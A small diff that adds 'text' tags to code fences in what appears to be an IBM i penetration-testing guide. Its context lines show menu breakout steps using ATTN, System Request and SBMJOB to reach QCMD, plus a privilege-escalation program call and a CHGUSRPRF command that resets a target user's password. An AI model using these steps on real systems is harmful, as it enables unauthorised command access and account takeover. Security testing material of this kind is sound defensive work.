@@ -36,7 +36,7 @@ Two breakout paths:
 2. **ATTN key → System Request menu (option 2) → SBMJOB**: Submit job calling
    `QSYS/QCMD` (CL command processor) — LMTCPB doesn't apply to submitted jobs
 
-```
+```text
 # Step 1: Connect via TN5250 terminal emulator (port 23)
 # Path A: Press ATTN → Operational Assistant → F9 → CL command line
 # Path B: Press ATTN → System Request → option 2 → submit:
@@ -160,7 +160,7 @@ PGM PARM(&U)
 ENDPGM
 ```
 
-```
+```text
 CALL PENTEST/PRIVESC <ALLOBJ_PROFILE>
 /* With *SECADM: */
 CHGUSRPRF USRPRF(TARGET_USER) PASSWORD(new_password)
